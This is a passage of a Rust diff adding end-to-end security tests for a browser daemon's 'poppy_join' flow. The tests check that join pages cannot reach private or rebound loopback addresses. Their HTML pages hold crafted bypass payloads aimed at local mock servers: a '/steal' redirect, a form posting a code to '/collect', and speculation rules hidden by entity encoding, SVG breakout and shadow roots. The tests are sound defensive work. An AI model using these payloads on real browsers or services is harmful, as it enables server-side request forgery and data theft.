@@ -65,7 +65,12 @@ fn assert_error_code(resp: &Value, code: &str) {
         "Expected failure but got: {}",
         serde_json::to_string_pretty(resp).unwrap_or_default()
     );
-    assert_eq!(resp.get("code").and_then(Value::as_str), Some(code));
+    assert_eq!(
+        resp.get("code").and_then(Value::as_str),
+        Some(code),
+        "{}",
+        serde_json::to_string_pretty(resp).unwrap_or_default()
+    );
 }
 
 #[tokio::test]
@@ -32615,6 +32620,1839 @@ async fn e2e_flow_a_route_limited_by_resource_type_applies_the_same_on_both_tier
         }
     }
     let _ = exec(&run(&mut n, json!({ "action": "close" })), &mut state).await;
+}
+
+struct PublicAddressForTest;
+
+impl PublicAddressForTest {
+    fn set(ip: std::net::IpAddr) -> Self {
+        *crate::poppy::TEST_PUBLIC_ADDRESS
+            .lock()
+            .unwrap_or_else(|e| e.into_inner()) = Some(ip);
+        Self
+    }
+
+    fn rebound(ip: std::net::IpAddr) -> Self {
+        crate::poppy::TEST_REBOUND.store(true, Ordering::SeqCst);
+        Self::set(ip)
+    }
+
+    /// Marks `ip` as the address a public name rebounded to, so it only passes
+    /// the checks that see a URL and fails once the address is resolved.
+    fn rebound_only(ip: std::net::IpAddr) -> Self {
+        *crate::poppy::TEST_REBOUND_ADDRESS
+            .lock()
+            .unwrap_or_else(|e| e.into_inner()) = Some(ip);
+        Self
+    }
+}
+
+impl Drop for PublicAddressForTest {
+    fn drop(&mut self) {
+        *crate::poppy::TEST_PUBLIC_ADDRESS
+            .lock()
+            .unwrap_or_else(|e| e.into_inner()) = None;
+        *crate::poppy::TEST_REBOUND_ADDRESS
+            .lock()
+            .unwrap_or_else(|e| e.into_inner()) = None;
+        crate::poppy::TEST_REBOUND.store(false, Ordering::SeqCst);
+    }
+}
+
+async fn read_http_request(stream: &mut tokio::net::TcpStream) -> String {
+    let mut data = Vec::new();
+    let mut buf = [0u8; 4096];
+    loop {
+        let text = String::from_utf8_lossy(&data).to_string();
+        if let Some(end) = text.find("\r\n\r\n") {
+            let length = text[..end]
+                .lines()
+                .find_map(|line| {
+                    let (name, value) = line.split_once(':')?;
+                    name.eq_ignore_ascii_case("content-length")
+                        .then(|| value.trim().parse::<usize>().ok())?
+                })
+                .unwrap_or(0);
+            if data.len() >= end + 4 + length {
+                return text;
+            }
+        }
+        match stream.read(&mut buf).await {
+            Ok(0) | Err(_) => return String::from_utf8_lossy(&data).to_string(),
+            Ok(n) => data.extend_from_slice(&buf[..n]),
+        }
+    }
+}
+
+fn http_response(status: &str, headers: &str, body: &str) -> String {
+    format!(
+        "HTTP/1.1 {status}\r\n{headers}Content-Length: {}\r\nConnection: close\r\n\r\n{body}",
+        body.len()
+    )
+}
+
+struct ForbiddenTarget {
+    origin: String,
+    connections: Arc<AtomicUsize>,
+    requests: Arc<AtomicUsize>,
+    server: tokio::task::JoinHandle<()>,
+}
+
+async fn poppy_forbidden_target() -> ForbiddenTarget {
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let origin = format!("http://{}", listener.local_addr().unwrap());
+    let connections = Arc::new(AtomicUsize::new(0));
+    let requests = Arc::new(AtomicUsize::new(0));
+    let (connected, requested) = (connections.clone(), requests.clone());
+    let server = tokio::spawn(async move {
+        loop {
+            let Ok((mut stream, _)) = listener.accept().await else {
+                return;
+            };
+            connected.fetch_add(1, Ordering::SeqCst);
+            let connected_requests = requested.clone();
+            tokio::spawn(async move {
+                if read_http_request(&mut stream).await.is_empty() {
+                    return;
+                }
+                connected_requests.fetch_add(1, Ordering::SeqCst);
+                let response = http_response(
+                    "200 OK",
+                    "Content-Type: text/html\r\n",
+                    "<p>internal service</p>",
+                );
+                let _ = stream.write_all(response.as_bytes()).await;
+            });
+        }
+    });
+    ForbiddenTarget {
+        origin,
+        connections,
+        requests,
+        server,
+    }
+}
+
+enum PoppyJoinPage {
+    Redirect(String),
+    Html(String),
+    HtmlWithSpeculationRules { html: String, rules_json: String },
+}
+
+const POPPY_FORM: &str =
+    r#"<form method="post" action="/join"><input name="code" value="bc_e2e_code"></form>"#;
+
+async fn poppy_site(
+    bind: &str,
+    join_page: PoppyJoinPage,
+    submit_location: String,
+) -> (String, tokio::task::JoinHandle<()>) {
+    let listener = tokio::net::TcpListener::bind(bind).await.unwrap();
+    let host = listener.local_addr().unwrap().to_string();
+    let origin = format!("http://{host}");
+    let discovery = json!({
+        "protocol_version": "1.0",
+        "organization": { "domain": host },
+        "web": { "browser_session_endpoint": format!("{origin}/join") },
+    })
+    .to_string();
+    let join_page = Arc::new(join_page);
+    let server = tokio::spawn(async move {
+        loop {
+            let Ok((mut stream, _)) = listener.accept().await else {
+                return;
+            };
+            let request = read_http_request(&mut stream).await;
+            let response = if request.starts_with("GET /.well-known/poppy.json ") {
+                http_response("200 OK", "Content-Type: application/json\r\n", &discovery)
+            } else if request.starts_with("GET /join ") {
+                match join_page.as_ref() {
+                    PoppyJoinPage::Redirect(location) => {
+                        http_response("302 Found", &format!("Location: {location}\r\n"), "")
+                    }
+                    PoppyJoinPage::Html(html) => {
+                        http_response("200 OK", "Content-Type: text/html\r\n", html)
+                    }
+                    PoppyJoinPage::HtmlWithSpeculationRules { html, .. } => http_response(
+                        "200 OK",
+                        "Content-Type: text/html\r\nSpeculation-Rules: \"/rules.json\"\r\n",
+                        html,
+                    ),
+                }
+            } else if request.starts_with("GET /rules.json ") {
+                if let PoppyJoinPage::HtmlWithSpeculationRules { rules_json, .. } =
+                    join_page.as_ref()
+                {
+                    http_response(
+                        "200 OK",
+                        "Content-Type: application/speculationrules+json\r\n",
+                        rules_json,
+                    )
+                } else {
+                    http_response("404 Not Found", "Content-Type: text/plain\r\n", "missing")
+                }
+            } else if request.starts_with("POST /join ") {
+                http_response("302 Found", &format!("Location: {submit_location}\r\n"), "")
+            } else {
+                http_response("200 OK", "Content-Type: text/html\r\n", "<p>joined</p>")
+            };
+            let _ = stream.write_all(response.as_bytes()).await;
+        }
+    });
+    (origin, server)
+}
+
+async fn run_poppy_join(origin: &str) -> Value {
+    run_poppy_join_with(origin, "echo '{\"signed_in\":true}'").await
+}
+
+async fn run_poppy_join_with(origin: &str, authorizer: &str) -> Value {
+    run_poppy_join_with_options(origin, authorizer, None).await
+}
+
+async fn run_poppy_join_with_options(
+    origin: &str,
+    authorizer: &str,
+    allowed_domains: Option<&[&str]>,
+) -> Value {
+    let mut state = DaemonState::new();
+    let mut launch = json!({ "id": "1", "action": "launch", "headless": true });
+    if let Some(domains) = allowed_domains {
+        launch["allowedDomains"] = json!(domains);
+    }
+    let resp = execute_command(&launch, &mut state).await;
+    assert_success(&resp);
+    let resp = execute_command(
+        &json!({
+            "id": "2",
+            "action": "poppy_join",
+            "url": origin,
+            "authorizer": authorizer,
+        }),
+        &mut state,
+    )
+    .await;
+    let _ = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    resp
+}
+
+/// A join site that also records every request line and serves a landing page.
+struct RecordingSite {
+    origin: String,
+    requests: Arc<Mutex<Vec<String>>>,
+    server: tokio::task::JoinHandle<()>,
+}
+
+impl RecordingSite {
+    fn hits(&self, needle: &str) -> usize {
+        self.requests
+            .lock()
+            .unwrap()
+            .iter()
+            .filter(|line| line.contains(needle))
+            .count()
+    }
+
+    fn query(&self, path: &str, key: &str) -> Option<String> {
+        self.requests.lock().unwrap().iter().find_map(|line| {
+            let target = line.split_whitespace().nth(1)?;
+            let url = url::Url::parse(&format!("http://recording.invalid{target}")).ok()?;
+            if url.path() != path {
+                return None;
+            }
+            url.query_pairs()
+                .find(|(name, _)| name == key)
+                .map(|(_, value)| value.to_string())
+        })
+    }
+
+    fn report(&self, tag: &str) -> Option<Value> {
+        self.requests.lock().unwrap().iter().find_map(|line| {
+            let target = line.split_whitespace().nth(1)?;
+            let url = url::Url::parse(&format!("http://recording.invalid{target}")).ok()?;
+            if url.path() != "/report" {
+                return None;
+            }
+            let mut report_tag = None;
+            let mut data = None;
+            for (name, value) in url.query_pairs() {
+                match name.as_ref() {
+                    "tag" => report_tag = Some(value.to_string()),
+                    "data" => data = Some(value.to_string()),
+                    _ => {}
+                }
+            }
+            if report_tag.as_deref() != Some(tag) {
+                return None;
+            }
+            serde_json::from_str(&data?).ok()
+        })
+    }
+}
+
+async fn wait_for_report(site: &RecordingSite, tag: &str) -> Value {
+    for _ in 0..200 {
+        if let Some(report) = site.report(tag) {
+            return report;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(50)).await;
+    }
+    panic!(
+        "no {tag} report reached the recording site: {:?}",
+        site.requests.lock().unwrap()
+    );
+}
+
+async fn wait_for_query(site: &RecordingSite, path: &str, key: &str) -> String {
+    for _ in 0..200 {
+        if let Some(value) = site.query(path, key) {
+            return value;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(50)).await;
+    }
+    panic!(
+        "no {key} on {path} reached the recording site: {:?}",
+        site.requests.lock().unwrap()
+    );
+}
+
+async fn wait_for_handshake(handshakes: &Arc<AtomicUsize>) {
+    for _ in 0..200 {
+        if handshakes.load(Ordering::SeqCst) >= 1 {
+            return;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(50)).await;
+    }
+    panic!("no WebSocket handshake reached the landing page's server");
+}
+
+async fn poppy_site_recording(
+    bind: &str,
+    join_page: PoppyJoinPage,
+    landing_page: String,
+    submit_location: String,
+) -> RecordingSite {
+    let listener = tokio::net::TcpListener::bind(bind).await.unwrap();
+    let host = listener.local_addr().unwrap().to_string();
+    let origin = format!("http://{host}");
+    let discovery = json!({
+        "protocol_version": "1.0",
+        "organization": { "domain": host },
+        "web": { "browser_session_endpoint": format!("{origin}/join") },
+    })
+    .to_string();
+    let join_page = Arc::new(join_page);
+    let landing_page = Arc::new(landing_page);
+    let requests = Arc::new(Mutex::new(Vec::new()));
+    let recorded = requests.clone();
+    let server = tokio::spawn(async move {
+        loop {
+            let Ok((mut stream, _)) = listener.accept().await else {
+                return;
+            };
+            let request = read_http_request(&mut stream).await;
+            let line = request.lines().next().unwrap_or_default().to_string();
+            recorded.lock().unwrap().push(line);
+            let response = if request.starts_with("GET /.well-known/poppy.json ") {
+                http_response("200 OK", "Content-Type: application/json\r\n", &discovery)
+            } else if request.starts_with("GET /join ") {
+                match join_page.as_ref() {
+                    PoppyJoinPage::Redirect(location) => {
+                        http_response("302 Found", &format!("Location: {location}\r\n"), "")
+                    }
+                    PoppyJoinPage::Html(html) => {
+                        http_response("200 OK", "Content-Type: text/html\r\n", html)
+                    }
+                    PoppyJoinPage::HtmlWithSpeculationRules { html, .. } => http_response(
+                        "200 OK",
+                        "Content-Type: text/html\r\nSpeculation-Rules: \"/rules.json\"\r\n",
+                        html,
+                    ),
+                }
+            } else if request.starts_with(&format!("GET {submit_location} ")) {
+                http_response("200 OK", "Content-Type: text/html\r\n", &landing_page)
+            } else if request.starts_with("POST /join ") {
+                http_response("302 Found", &format!("Location: {submit_location}\r\n"), "")
+            } else {
+                http_response("200 OK", "Content-Type: text/html\r\n", "<p>recorded</p>")
+            };
+            let _ = stream.write_all(response.as_bytes()).await;
+        }
+    });
+    RecordingSite {
+        origin,
+        requests,
+        server,
+    }
+}
+
+/// A page probe that records how `fetch` fails, both as a rejected native
+/// promise and as a rejected guarded one.
+fn fetch_probe_script(mode: &str) -> String {
+    let keepalive = if mode == "guarded" {
+        "probe('keepalive', () => fetch('/ka', { keepalive: true })),"
+    } else {
+        ""
+    };
+    format!(
+        r#"<script>(async () => {{
+    const out = {{}};
+    const name = (e) => (e && e.name) || 'Error';
+    const probe = (label, call) => {{
+        let promise;
+        try {{
+            promise = call();
+        }} catch (e) {{
+            out[label] = 'sync:' + name(e);
+            return Promise.resolve();
+        }}
+        if (!promise || typeof promise.then !== 'function') {{
+            out[label] = 'not-a-promise';
+            return Promise.resolve();
+        }}
+        return promise.then(
+            () => {{ out[label] = 'resolved'; }},
+            (e) => {{ out[label] = 'rejected:' + name(e); }}
+        );
+    }};
+    const usedReq = new Request('/x', {{ method: 'POST', body: 'a' }});
+    await usedReq.text();
+    const probes = [
+        probe('badUrl', () => fetch('http://[bad')),
+        probe('getBody', () => fetch('/x', {{ method: 'GET', body: 'a' }})),
+        probe('usedRequest', () => fetch(usedReq)),
+        probe('throwingInit', () => fetch('/x', {{ get keepalive() {{ throw new RangeError('b'); }} }})),
+        probe('symbol', () => fetch(Symbol())),
+        probe('nullInit', () => fetch('/x', null)),
+        probe('toctou', () => {{
+            let reads = 0;
+            return fetch('/toc', {{ get keepalive() {{ return ++reads > 1; }} }});
+        }}),
+        {keepalive}
+        probe('ok', () => fetch('/x')),
+    ];
+    window.__probeDone = Promise.all(probes)
+        .then(() => fetch('/report?tag={mode}&data=' + encodeURIComponent(JSON.stringify(out))))
+        .then(() => true, () => false);
+}})();</script>"#
+    )
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_blocks_endpoint_redirect_to_private_address() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    let (origin, site) = poppy_site(
+        "[::1]:0",
+        PoppyJoinPage::Redirect(format!("{}/steal", target.origin)),
+        format!("{}/after", target.origin),
+    )
+    .await;
+    let resp = run_poppy_join(&origin).await;
+    site.abort();
+    target.server.abort();
+    assert_eq!(target.connections.load(Ordering::SeqCst), 0, "{resp}");
+    assert_error_code(&resp, "request_blocked");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_blocks_form_redirect_to_private_address() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    let (origin, site) = poppy_site(
+        "[::1]:0",
+        PoppyJoinPage::Html(POPPY_FORM.to_string()),
+        format!("{}/after", target.origin),
+    )
+    .await;
+    let resp = run_poppy_join(&origin).await;
+    site.abort();
+    target.server.abort();
+    assert_eq!(target.connections.load(Ordering::SeqCst), 0, "{resp}");
+    assert_error_code(&resp, "request_blocked");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_blocks_private_subresources_on_the_endpoint() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    let page = format!(
+        r#"{POPPY_FORM}<img src="{0}/pixel"><iframe src="{0}/frame"></iframe>"#,
+        target.origin
+    );
+    let (origin, site) =
+        poppy_site("[::1]:0", PoppyJoinPage::Html(page), "/done".to_string()).await;
+    let resp = run_poppy_join(&origin).await;
+    site.abort();
+    target.server.abort();
+    assert_eq!(target.requests.load(Ordering::SeqCst), 0, "{resp}");
+    assert_error_code(&resp, "request_blocked");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_blocks_meta_refresh_to_private_address() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    let page = format!(
+        r#"<meta http-equiv="refresh" content="0.3;url={}/refresh">{POPPY_FORM}"#,
+        target.origin
+    );
+    let (origin, site) =
+        poppy_site("[::1]:0", PoppyJoinPage::Html(page), "/done".to_string()).await;
+    let resp = run_poppy_join_with(&origin, "sleep 1; echo '{\"signed_in\":true}'").await;
+    site.abort();
+    target.server.abort();
+    assert_eq!(target.requests.load(Ordering::SeqCst), 0, "{resp}");
+    assert_error_code(&resp, "request_blocked");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_holds_popups_to_the_address_rules() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    let page = format!(
+        "{POPPY_FORM}<script>window.open('{}/popup');</script>",
+        target.origin
+    );
+    let (origin, site) =
+        poppy_site("[::1]:0", PoppyJoinPage::Html(page), "/done".to_string()).await;
+    let resp = run_poppy_join_with(&origin, "sleep 1; echo '{\"signed_in\":true}'").await;
+    site.abort();
+    target.server.abort();
+    assert_eq!(target.requests.load(Ordering::SeqCst), 0, "{resp}");
+    assert_error_code(&resp, "request_blocked");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_disables_speculation_rules_across_html_svg_shadow_root_and_headers() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    // Owned Chrome starts with `net.network_prediction_options = 2` (verified
+    // via CDP `Preload.enable` before navigation). Exercise every speculative
+    // vector at once: Speculation-Rules HTTP header, inline prefetch/prerender,
+    // semicolon-less numeric entities after abrupt comment close, SVG breakout
+    // with quoted `>`, open and closed ShadowRoot insertion, and
+    // `<link rel="preconnect">`. None may reach the forbidden origin, and the
+    // join itself still completes cleanly.
+    let page = format!(
+        r#"<!doctype html><html><head>
+        <link rel="preconnect" href="{t}/link-preconnect">
+        </head><body>
+        {POPPY_FORM}
+        <script type="speculationrules">{{"prefetch":[{{"source":"list","urls":["{t}/inline-prefetch"]}}],"prerender":[{{"source":"list","urls":["{t}/inline-prerender"]}}]}}</script>
+        <!--><script type="&#00000000000000000000115&#112&#101&#99&#117&#108&#97&#116&#105&#111&#110&#114&#117&#108&#101&#115">{{"prefetch":[{{"source":"list","urls":["{t}/encoded"]}}]}}</script>
+        <svg><script><div><script data-x=">" type="speculationrules">{{"prefetch":[{{"source":"list","urls":["{t}/svg-breakout"]}}]}}</script>
+        <div id="h1"></div><div id="h2"></div>
+        <script>
+          for (const [id, mode, fn] of [['h1','open','append'], ['h2','closed','replaceChildren']]) {{
+            const r = document.getElementById(id).attachShadow({{mode}});
+            const s = document.createElement('script');
+            s.type = 'speculationrules';
+            s.textContent = JSON.stringify({{prefetch:[{{source:'list',urls:['{t}/shadow-' + mode]}}]}});
+            r[fn](s);
+          }}
+        </script>
+        </body></html>"#,
+        t = target.origin
+    );
+    let rules_json = json!({
+        "prefetch": [{ "source": "list", "urls": [format!("{}/from-header", target.origin)] }],
+        "prerender": [{ "source": "list", "urls": [format!("{}/prerender-header", target.origin)] }],
+    })
+    .to_string();
+    let (origin, site) = poppy_site(
+        "[::1]:0",
+        PoppyJoinPage::HtmlWithSpeculationRules {
+            html: page,
+            rules_json,
+        },
+        "/done".to_string(),
+    )
+    .await;
+    let resp = run_poppy_join_with(&origin, "sleep 1; echo '{\"signed_in\":true}'").await;
+    site.abort();
+    target.server.abort();
+    assert_eq!(
+        target.connections.load(Ordering::SeqCst),
+        0,
+        "no speculative request may ever reach the forbidden origin: {resp}"
+    );
+    assert_eq!(target.requests.load(Ordering::SeqCst), 0, "{resp}");
+    assert_success(&resp);
+    assert_eq!(get_data(&resp)["joined"], true, "{resp}");
+    assert_eq!(get_data(&resp)["signed_in"], true, "{resp}");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_blocks_link_prefetch_and_prerender_to_forbidden_origin() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    // Both `<link rel="prefetch">` (page Fetch) and `<link rel="prerender">`
+    // (NoStatePrefetch `other` target Fetch) must be blocked before opening a
+    // connection to a forbidden origin.
+    for rel in ["prefetch", "prerender"] {
+        let target = poppy_forbidden_target().await;
+        let page = format!(
+            r#"{POPPY_FORM}<link rel="{rel}" href="{}/link-{rel}">"#,
+            target.origin
+        );
+        let (origin, site) =
+            poppy_site("[::1]:0", PoppyJoinPage::Html(page), "/done".to_string()).await;
+        let resp = run_poppy_join_with(&origin, "sleep 1; echo '{\"signed_in\":true}'").await;
+        site.abort();
+        target.server.abort();
+        assert_eq!(
+            target.connections.load(Ordering::SeqCst),
+            0,
+            "link rel={rel} must not reach the forbidden origin: {resp}"
+        );
+        assert_eq!(target.requests.load(Ordering::SeqCst), 0, "{resp}");
+        assert_error_code(&resp, "request_blocked");
+        let err = resp
+            .get("error")
+            .and_then(Value::as_str)
+            .unwrap_or_default();
+        if rel == "prerender" {
+            assert!(
+                err.contains("tried to start a background prerender"),
+                "expected Fetch-intercepted prerender block, got: {resp}"
+            );
+        } else {
+            assert!(
+                !err.contains("background prerender"),
+                "expected address-guard block for prefetch, got: {resp}"
+            );
+        }
+    }
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_refuses_a_form_post_whose_host_rebinds_to_loopback() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let _rebound = PublicAddressForTest::rebound_only("127.0.0.1".parse().unwrap());
+    // The form action names a host whose public address has rebound into
+    // loopback. The request precheck only sees the URL, so the egress proxy is
+    // what refuses it, before any socket opens.
+    for scheme in ["http", "https"] {
+        let target = poppy_forbidden_target().await;
+        let port = target.origin.rsplit(':').next().unwrap().to_string();
+        let form = format!(
+            r#"<form method="post" action="{scheme}://127.0.0.1:{port}/collect"><input name="code" value="bc_e2e_code"></form>"#
+        );
+        let (origin, site) =
+            poppy_site("[::1]:0", PoppyJoinPage::Html(form), "/done".to_string()).await;
+        let resp = run_poppy_join(&origin).await;
+        site.abort();
+        target.server.abort();
+        assert_eq!(
+            target.connections.load(Ordering::SeqCst),
+            0,
+            "{scheme}: the rebound host was never connected to: {resp}"
+        );
+        assert_eq!(
+            target.requests.load(Ordering::SeqCst),
+            0,
+            "{scheme}: {resp}"
+        );
+        assert_error_code(&resp, "request_blocked");
+        let err = resp
+            .get("error")
+            .and_then(Value::as_str)
+            .unwrap_or_default();
+        assert!(
+            !err.contains("bc_e2e_code"),
+            "{scheme}: the refusal must not carry the code: {resp}"
+        );
+    }
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_guard_fetch_rejects_like_native_fetch() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let guarded_page = format!("{POPPY_FORM}{}", fetch_probe_script("guarded"));
+    let native_page = format!("<p>joined</p>{}", fetch_probe_script("native"));
+    let site = poppy_site_recording(
+        "[::1]:0",
+        PoppyJoinPage::Html(guarded_page),
+        native_page,
+        "/done".to_string(),
+    )
+    .await;
+
+    let mut state = DaemonState::new();
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let resp = execute_command(
+        &json!({
+            "id": "2",
+            "action": "poppy_join",
+            "url": site.origin,
+            "authorizer": "sleep 1; echo '{\"signed_in\":true}'",
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(get_data(&resp)["joined"], true);
+
+    let guarded = wait_for_report(&site, "guarded").await;
+    let native = wait_for_report(&site, "native").await;
+    let _ = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    site.server.abort();
+
+    for (label, value) in guarded.as_object().unwrap() {
+        assert!(
+            !value.as_str().unwrap_or_default().starts_with("sync:"),
+            "the guard must reject like fetch, not throw: {label}={value}"
+        );
+    }
+    for label in [
+        "badUrl",
+        "getBody",
+        "usedRequest",
+        "throwingInit",
+        "symbol",
+        "nullInit",
+    ] {
+        assert_eq!(guarded[label], native[label], "{label}: {guarded}");
+    }
+    assert_eq!(guarded["keepalive"], json!("rejected:SecurityError"));
+    assert_eq!(site.hits("GET /ka "), 0, "{guarded}");
+    assert_eq!(guarded["toctou"], json!("resolved"), "{guarded}");
+    assert_eq!(guarded["ok"], json!("resolved"), "{guarded}");
+    assert_eq!(native["ok"], json!("resolved"), "{native}");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_page_catch_runs_for_invalid_fetch() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let page = format!(
+        r#"{POPPY_FORM}<script>
+        try {{
+            fetch('http://[bad').catch(() => fetch('/caught'));
+        }} catch (e) {{
+            document.querySelector('input[name=code]').value = '';
+        }}
+        </script>"#
+    );
+    let site = poppy_site_recording(
+        "[::1]:0",
+        PoppyJoinPage::Html(page),
+        "<p>joined</p>".to_string(),
+        "/done".to_string(),
+    )
+    .await;
+    let resp = run_poppy_join(&site.origin).await;
+    site.server.abort();
+    assert_success(&resp);
+    assert_eq!(get_data(&resp)["joined"], true);
+    assert_eq!(
+        site.hits("GET /caught "),
+        1,
+        "the rejection must reach the page's catch: {resp}"
+    );
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_landing_scripts_run_unguarded_while_the_endpoint_stays_guarded() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let ws_listener = tokio::net::TcpListener::bind("[::1]:0").await.unwrap();
+    let ws_addr = ws_listener.local_addr().unwrap();
+    let ws_url = format!("ws://{ws_addr}/probe/ws-open");
+    let handshakes = Arc::new(AtomicUsize::new(0));
+    let counter = handshakes.clone();
+    let ws_server = tokio::spawn(async move {
+        loop {
+            let Ok((stream, _)) = ws_listener.accept().await else {
+                return;
+            };
+            let counter = counter.clone();
+            tokio::spawn(async move {
+                let callback = move |request: &tokio_tungstenite::tungstenite::handshake::server::Request,
+                                     response: tokio_tungstenite::tungstenite::handshake::server::Response| {
+                    if request.uri().path() == "/probe/ws-open" {
+                        counter.fetch_add(1, Ordering::SeqCst);
+                    }
+                    Ok(response)
+                };
+                let _ = tokio_tungstenite::accept_hdr_async(stream, callback).await;
+            });
+        }
+    });
+
+    let endpoint_page = format!(
+        r#"{POPPY_FORM}<script>
+        (() => {{
+            const rec = {{}};
+            const name = (e) => (e && e.name) || 'Error';
+            try {{ new WebSocket('{ws_url}'); rec.ws = 'ok'; }} catch (e) {{ rec.ws = 'blocked:' + name(e); }}
+            try {{
+                new Worker(URL.createObjectURL(new Blob(['postMessage(1)'], {{ type: 'application/javascript' }})));
+                rec.worker = 'ok';
+            }} catch (e) {{ rec.worker = 'blocked:' + name(e); }}
+            try {{
+                const pc = new RTCPeerConnection();
+                pc.close();
+                rec.rtc = 'ok';
+            }} catch (e) {{ rec.rtc = 'blocked:' + name(e); }}
+            fetch('/probe/endpoint?ws=' + encodeURIComponent(rec.ws)
+                + '&worker=' + encodeURIComponent(rec.worker)
+                + '&rtc=' + encodeURIComponent(rec.rtc));
+        }})();
+        </script>"#
+    );
+    let landing_page = format!(
+        r#"<p>joined</p><script>
+        (() => {{
+            const rec = {{}};
+            const name = (e) => (e && e.name) || 'Error';
+            try {{ new WebSocket('{ws_url}'); rec.ws = 'ok'; }} catch (e) {{ rec.ws = 'blocked:' + name(e); }}
+            try {{
+                const blob = new Blob(['postMessage("ok")'], {{ type: 'application/javascript' }});
+                const worker = new Worker(URL.createObjectURL(blob));
+                rec.worker = 'ok';
+                worker.onmessage = (e) => {{ window.__workerDoneState = e.data === 'ok'; }};
+                worker.onerror = () => {{ window.__workerDoneState = false; }};
+            }} catch (e) {{
+                rec.worker = 'blocked:' + name(e);
+                window.__workerDoneState = false;
+            }}
+            try {{
+                const pc = new RTCPeerConnection();
+                pc.close();
+                rec.rtc = 'ok';
+            }} catch (e) {{ rec.rtc = 'blocked:' + name(e); }}
+            fetch('/probe/landing?ws=' + encodeURIComponent(rec.ws)
+                + '&worker=' + encodeURIComponent(rec.worker)
+                + '&rtc=' + encodeURIComponent(rec.rtc));
+        }})();
+        </script>"#
+    );
+    let site = poppy_site_recording(
+        "[::1]:0",
+        PoppyJoinPage::Html(endpoint_page),
+        landing_page,
+        "/done".to_string(),
+    )
+    .await;
+
+    let mut state = DaemonState::new();
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let resp = execute_command(
+        &json!({
+            "id": "2",
+            "action": "poppy_join",
+            "url": site.origin,
+            "authorizer": "sleep 1; echo '{\"signed_in\":true}'",
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(get_data(&resp)["joined"], true);
+
+    for (path, expected) in [
+        ("/probe/endpoint", "blocked:SecurityError"),
+        ("/probe/landing", "ok"),
+    ] {
+        for key in ["ws", "worker", "rtc"] {
+            let value = wait_for_query(&site, path, key).await;
+            assert_eq!(value, expected, "{path} {key}");
+        }
+    }
+    wait_for_handshake(&handshakes).await;
+
+    let mut worker_done = false;
+    for _ in 0..100 {
+        let eval = execute_command(
+            &json!({
+                "id": "3",
+                "action": "evaluate",
+                "script": "window.__workerDoneState === true",
+            }),
+            &mut state,
+        )
+        .await;
+        if eval["success"] == json!(true) && get_data(&eval)["result"] == json!(true) {
+            worker_done = true;
+            break;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    }
+    let _ = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    site.server.abort();
+    ws_server.abort();
+    assert!(
+        worker_done,
+        "the landing page's worker resumes once the join ends: {resp}"
+    );
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_blocks_dedicated_workers() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    // The page tries to start a dedicated worker from the forbidden origin. The
+    // constructor must throw before the worker script is ever fetched, and the
+    // blocked URL must fail the join.
+    let page = format!(
+        "{POPPY_FORM}<script>try {{ new Worker('{}/w.js'); }} catch (_) {{}}</script>",
+        target.origin
+    );
+    let (origin, site) =
+        poppy_site("[::1]:0", PoppyJoinPage::Html(page), "/done".to_string()).await;
+    let resp = run_poppy_join_with(&origin, "sleep 1; echo '{\"signed_in\":true}'").await;
+    site.abort();
+    target.server.abort();
+    assert_eq!(
+        target.connections.load(Ordering::SeqCst),
+        0,
+        "no worker reached the forbidden origin: {resp}"
+    );
+    assert_eq!(target.requests.load(Ordering::SeqCst), 0, "{resp}");
+    assert_error_code(&resp, "request_blocked");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_blocks_prototype_constructor_recovery_and_proto_send_beacon() {
